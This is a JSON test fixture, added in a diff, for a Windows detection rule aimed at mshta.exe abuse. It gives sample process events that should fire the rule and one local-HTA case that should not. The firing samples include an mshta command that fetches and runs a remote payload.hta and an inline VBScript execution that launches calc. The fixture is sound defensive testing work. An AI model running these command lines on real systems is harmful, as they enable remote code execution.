@@ -1,0 +1,58 @@
+{
+  "rule": "SIQ-WIN-EXEC-007",
+  "fire": [
+    {
+      "name": "remote hta",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "QG\\alice",
+          "process": {
+            "process_name": "mshta.exe",
+            "command_line": "mshta.exe http://10.0.0.5/payload.hta",
+            "parent_name": "explorer.exe",
+            "pid": 4100,
+            "ppid": 3900,
+            "process_path": "C:\\Windows\\System32\\mshta.exe"
+          }
+        }
+      ]
+    },
+    {
+      "name": "inline vbscript",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "QG\\alice",
+          "process": {
+            "process_name": "mshta.exe",
+            "command_line": "mshta vbscript:Execute(\"CreateObject(\"\"WScript.Shell\"\").Run \"\"calc\"\":close\")",
+            "parent_name": "explorer.exe",
+            "pid": 4100,
+            "ppid": 3900,
+            "process_path": "C:\\Windows\\System32\\mshta.exe"
+          }
+        }
+      ]
+    }
+  ],
+  "benign": [
+    {
+      "name": "local hta",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "QG\\alice",
+          "process": {
+            "process_name": "mshta.exe",
+            "command_line": "mshta.exe C:\\Program Files\\Vendor\\setup.hta",
+            "parent_name": "explorer.exe",
+            "pid": 4100,
+            "ppid": 3900,
+            "process_path": "C:\\Windows\\System32\\mshta.exe"
+          }
+        }
+      ]
+    }
+  ]
+}
